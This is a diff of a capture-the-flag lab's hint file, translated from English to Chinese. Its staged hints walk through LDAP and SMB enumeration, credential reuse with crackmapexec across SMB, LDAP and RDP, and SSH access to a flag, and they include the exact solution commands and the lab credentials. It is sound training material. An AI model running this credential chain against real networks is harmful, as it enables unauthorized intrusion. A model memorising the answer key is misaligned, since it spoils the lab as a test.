@@ -25,62 +25,56 @@ hints:
   - id: 1
     unlock_after_minutes: 0
     text: |
-      ## Understanding the Credential Discovery and Reuse Chain
+      ## 理解凭据发现与重用链
 
-      A **credential chain** is the complete attack path from initial
-      enumeration through credential discovery to lateral movement via
-      credential reuse. This represents how real attackers systematically
-      compromise networks.
+      **凭据链**是从初始枚举开始，经过凭据发现，直到借助凭据重用实现横向移动的完整攻击路径。它体现了真实攻击者如何系统性地攻陷网络。
 
-      ### The Attack Chain
+      ### 攻击链
 
       ```
       Enumeration --> Credential Discovery --> Credential Reuse --> Access
       ```
 
-      Each phase builds on the previous:
+      每个阶段都建立在前一个阶段之上：
 
-      1. **Enumeration** - Discover services, shares, and information leaks
-      2. **Credential Discovery** - Find or deduce valid credentials
-      3. **Credential Reuse** - Test discovered credentials on other services
-      4. **Access** - Use successful authentication to retrieve sensitive data
+      1. **枚举** —— 发现服务、共享和信息泄露
+      2. **凭据发现** —— 找到或推断出有效凭据
+      3. **凭据重用** —— 在其他服务上测试已发现的凭据
+      4. **访问** —— 利用成功的认证获取敏感数据
 
-      ### Services in This Lab
+      ### 本靶场中的服务
 
-      | Service | Port | Purpose |
+      | 服务 | 端口 | 用途 |
       |---------|------|---------|
-      | SMB | 445 | File shares with enumerable information |
-      | RDP | 3389 | Remote Desktop for graphical access |
-      | LDAP | 389 | Directory services with user information |
+      | SMB | 445 | 含可枚举信息的文件共享 |
+      | RDP | 3389 | 用于图形化访问的远程桌面 |
+      | LDAP | 389 | 含用户信息的目录服务 |
 
-      ### LDAP - A New Service
+      ### LDAP —— 一项新服务
 
-      **LDAP (Lightweight Directory Access Protocol)** on port 389 is used
-      for directory services. It stores user accounts, groups, and
-      organizational information. LDAP enumeration can reveal:
-      - Usernames and account details
-      - Group memberships
-      - Organizational structure
-      - Sometimes even password-related attributes
+      端口 389 上的 **LDAP（轻量级目录访问协议）** 用于目录服务。它存储用户账户、组和组织信息。LDAP 枚举可以揭示：
+      - 用户名和账户详细信息
+      - 组成员关系
+      - 组织结构
+      - 有时甚至包括与密码相关的属性
 
-      ### Your Goal
+      ### 你的目标
 
-      Chain from enumeration through credential discovery to multi-service
-      reuse. Use information from one service to gain access to others.
+      从枚举出发，经过凭据发现，一直链接到多服务重用。利用来自某个服务的信息来获取对其他服务的访问权。
 
   - id: 2
     unlock_after_minutes: 5
     text: |
-      ## Tools for the Credential Chain
+      ## 凭据链所需工具
 
-      ### Enumeration Tools
+      ### 枚举工具
 
-      **nmap - Service Discovery:**
+      **nmap —— 服务发现：**
       ```bash
       nmap -sV -p 389,445,3389 <target>
       ```
 
-      **ldapsearch - LDAP Enumeration:**
+      **ldapsearch —— LDAP 枚举：**
       ```bash
       sudo apt install ldap-utils
 
@@ -91,55 +85,54 @@ hints:
       ldapsearch -x -H ldap://<target> -b "dc=example,dc=com" "(objectClass=person)"
       ```
 
-      **Key ldapsearch flags:**
-      | Flag | Purpose |
+      **ldapsearch 的关键参数：**
+      | 参数 | 用途 |
       |------|---------|
-      | `-x` | Simple authentication |
-      | `-H` | LDAP server URL |
-      | `-b` | Search base DN |
-      | `-D` | Bind DN (for authenticated queries) |
-      | `-w` | Bind password |
+      | `-x` | 简单认证 |
+      | `-H` | LDAP 服务器 URL |
+      | `-b` | 搜索基准 DN |
+      | `-D` | 绑定 DN（用于需要认证的查询） |
+      | `-w` | 绑定密码 |
 
-      ### Credential Testing Tools
+      ### 凭据测试工具
 
-      **smbclient:**
+      **smbclient：**
       ```bash
       smbclient -L //<target> -U <user>%<pass>
       ```
 
-      **crackmapexec (multi-protocol):**
+      **crackmapexec（多协议）：**
       ```bash
       crackmapexec smb <target> -u <user> -p <pass>
       crackmapexec rdp <target> -u <user> -p <pass>
       crackmapexec ldap <target> -u <user> -p <pass>
       ```
 
-      **xfreerdp:**
+      **xfreerdp：**
       ```bash
       xfreerdp /v:<target> /u:<user> /p:<pass> /cert:ignore
       ```
 
-      ### enum4linux - Combined SMB/LDAP Enumeration
+      ### enum4linux —— SMB/LDAP 组合枚举
       ```bash
       sudo apt install enum4linux
 
       enum4linux -a <target>
       ```
 
-      This tool combines SMB and LDAP enumeration to extract
-      users, shares, groups, and policies.
+      该工具结合 SMB 与 LDAP 枚举，提取用户、共享、组和策略。
 
   - id: 3
     unlock_after_minutes: 10
     text: |
-      ## Practical Credential Chain Examples
+      ## 凭据链实战示例
 
-      ### Step 1: Service Discovery
+      ### 第 1 步：服务发现
       ```bash
       nmap -sV -p 389,445,3389 <target>
       ```
 
-      Expected output:
+      预期输出：
       ```
       PORT     STATE SERVICE       VERSION
       389/tcp  open  ldap          OpenLDAP
@@ -147,13 +140,13 @@ hints:
       3389/tcp open  ms-wbt-server xrdp
       ```
 
-      ### Step 2: LDAP Enumeration
+      ### 第 2 步：LDAP 枚举
       ```bash
       # Try anonymous LDAP query to discover the directory structure
       ldapsearch -x -H ldap://<target> -s base namingContexts
       ```
 
-      This reveals the base DN (e.g., `dc=financecorp,dc=local`).
+      这会揭示基准 DN（例如 `dc=financecorp,dc=local`）。
 
       ```bash
       # Enumerate all objects
@@ -163,7 +156,7 @@ hints:
       ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" "(objectClass=person)" cn uid
       ```
 
-      ### Step 3: SMB Enumeration
+      ### 第 3 步：SMB 枚举
       ```bash
       # Try anonymous share listing
       smbclient -L //<target> -N
@@ -172,7 +165,7 @@ hints:
       enum4linux -a <target>
       ```
 
-      ### Step 4: Test Discovered Credentials
+      ### 第 4 步：测试已发现的凭据
       ```bash
       # Test credentials on SMB
       crackmapexec smb <target> -u admin -p password123
@@ -184,23 +177,23 @@ hints:
       crackmapexec rdp <target> -u admin -p password123
       ```
 
-      ### Key Insight
+      ### 关键思路
 
-      The chain works by: LDAP/SMB enumeration reveals usernames -->
-      test common passwords --> reuse valid credentials across services.
+      这条链的运作方式是：LDAP/SMB 枚举揭示用户名 -->
+      测试常见密码 --> 在各服务间重用有效凭据。
 
   - id: 4
     unlock_after_minutes: 15
     text: |
-      ## Step-by-Step Credential Chain Workflow
+      ## 凭据链分步工作流程
 
-      ### Phase 1: Reconnaissance and Service Discovery
+      ### 阶段 1：侦察与服务发现
       ```bash
       # Full port scan
       nmap -sV -p 389,445,3389 <target>
       ```
 
-      ### Phase 2: LDAP Enumeration
+      ### 阶段 2：LDAP 枚举
       ```bash
       # Discover directory base
       ldapsearch -x -H ldap://<target> -s base namingContexts
@@ -210,12 +203,12 @@ hints:
         "(objectClass=person)" cn uid userPassword description
       ```
 
-      Look for:
-      - Usernames (cn, uid, sAMAccountName)
-      - Descriptions that may contain password hints
-      - Any exposed password attributes
+      留意：
+      - 用户名（cn、uid、sAMAccountName）
+      - 可能包含密码提示的描述字段
+      - 任何暴露的密码属性
 
-      ### Phase 3: SMB Enumeration
+      ### 阶段 3：SMB 枚举
       ```bash
       # List shares
       smbclient -L //<target> -U admin%password123
@@ -228,7 +221,7 @@ hints:
       smb: \> exit
       ```
 
-      ### Phase 4: Credential Reuse Testing
+      ### 阶段 4：凭据重用测试
       ```bash
       # Test credentials across all services
       crackmapexec smb <target> -u admin -p password123
@@ -236,7 +229,7 @@ hints:
       crackmapexec rdp <target> -u admin -p password123
       ```
 
-      ### Phase 5: Flag Retrieval
+      ### 阶段 5：获取 Flag
       ```bash
       # Connect via SSH
       ssh admin@<target>
@@ -244,57 +237,56 @@ hints:
       cat /tmp/private/flag.txt
       ```
 
-      The flag is at `/tmp/private/flag.txt`. SSH provides the most
-      direct path to retrieve it.
+      Flag 位于 `/tmp/private/flag.txt`。SSH 提供了最直接的获取路径。
 
   - id: 5
     unlock_after_minutes: 20
     text: |
-      ## Exact Commands to Solve This Lab
+      ## 解出本靶场的准确命令
 
-      ### 1. Discover Services
+      ### 1. 发现服务
       ```bash
       nmap -sV -p 389,445,3389 <target>
       ```
 
-      ### 2. Enumerate LDAP
+      ### 2. 枚举 LDAP
       ```bash
       ldapsearch -x -H ldap://<target> -s base namingContexts
       ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local"
       ```
 
-      ### 3. Test Credentials on All Services
+      ### 3. 对所有服务测试凭据
       ```bash
       crackmapexec smb <target> -u admin -p password123
       crackmapexec ldap <target> -u admin -p password123
       crackmapexec rdp <target> -u admin -p password123
       ```
 
-      ### 4. Access SMB Shares
+      ### 4. 访问 SMB 共享
       ```bash
       smbclient -L //<target> -U admin%password123
       smbclient //<target>/private -U admin%password123 -c "ls"
       ```
 
-      ### 5. Connect via SSH and Read Flag
+      ### 5. 通过 SSH 连接并读取 Flag
       ```bash
       ssh admin@<target>
       # Password: password123
       cat /tmp/private/flag.txt
       ```
 
-      ### Alternative: Authenticated LDAP Query for Flag
+      ### 备选方案：用已认证的 LDAP 查询获取 Flag
       ```bash
       ldapsearch -x -H ldap://<target> -D "cn=admin,dc=financecorp,dc=local" \
         -w password123 -b "dc=financecorp,dc=local"
       ```
 
-      ### Alternative: CrackMapExec Command Execution
+      ### 备选方案：使用 CrackMapExec 执行命令
       ```bash
       crackmapexec ssh <target> -u admin -p password123 -x "cat /tmp/private/flag.txt"
       ```
 
-      ### Alternative: Use enum4linux for Full Enumeration
+      ### 备选方案：用 enum4linux 做完整枚举
       ```bash
       enum4linux -a <target>
       ```
@@ -302,9 +294,9 @@ hints:
   - id: 6
     unlock_after_minutes: 25
     text: |
-      ## Complete Solution Walkthrough
+      ## 完整解法逐步讲解
 
-      ### Full Command Sequence
+      ### 完整命令序列
 
       ```bash
       # Step 1: Identify all services
@@ -344,7 +336,7 @@ hints:
       # Output: OCR{...}
       ```
 
-      ### The Complete Chain
+      ### 完整攻击链
 
       ```
       LDAP Enumeration    --> Discovered "admin" username
@@ -354,28 +346,24 @@ hints:
       SSH Access           --> Read /tmp/private/flag.txt
       ```
 
-      ### Summary
+      ### 小结
 
-      | Phase | Action | Tool | Result |
+      | 阶段 | 动作 | 工具 | 结果 |
       |-------|--------|------|--------|
-      | Recon | Port scan | `nmap` | Found 3 services |
-      | Enum | LDAP query | `ldapsearch` | Found admin user |
-      | Cred Test | SMB auth | `crackmapexec smb` | admin:password123 |
-      | Reuse | LDAP auth | `crackmapexec ldap` | Same creds work |
-      | Reuse | RDP auth | `crackmapexec rdp` | Same creds work |
-      | Access | SSH session | `ssh` | Read flag |
+      | 侦察 | 端口扫描 | `nmap` | 发现 3 个服务 |
+      | 枚举 | LDAP 查询 | `ldapsearch` | 发现 admin 用户 |
+      | 凭据测试 | SMB 认证 | `crackmapexec smb` | admin:password123 |
+      | 重用 | LDAP 认证 | `crackmapexec ldap` | 相同凭据有效 |
+      | 重用 | RDP 认证 | `crackmapexec rdp` | 相同凭据有效 |
+      | 访问 | SSH 会话 | `ssh` | 读取 Flag |
 
-      ### Key Takeaways
+      ### 关键要点
 
-      - The credential chain demonstrates the full attack path:
-        enumeration to discovery to reuse
-      - LDAP enumeration revealed the username, SMB confirmed the password,
-        and SSH provided the access path to the flag
-      - The same credentials `admin:password123` worked across all three
-        services (SMB, LDAP, RDP)
-      - In real assessments, this chain is the standard methodology for
-        lateral movement in Windows/Active Directory environments
-      - Submit the flag value in the format `OCR{...}`
+      - 凭据链展示了从枚举到凭据发现、再到重用的完整攻击路径
+      - LDAP 枚举揭示了用户名，SMB 确认了密码，SSH 则提供了通向 Flag 的访问路径
+      - 同一组凭据 `admin:password123` 在全部三个服务（SMB、LDAP、RDP）上都有效
+      - 在真实评估中，这条链是 Windows/Active Directory 环境中横向移动的标准方法论
+      - 请按 `OCR{...}` 的格式提交 Flag 值
 
 credentials:
   - username: "admin"
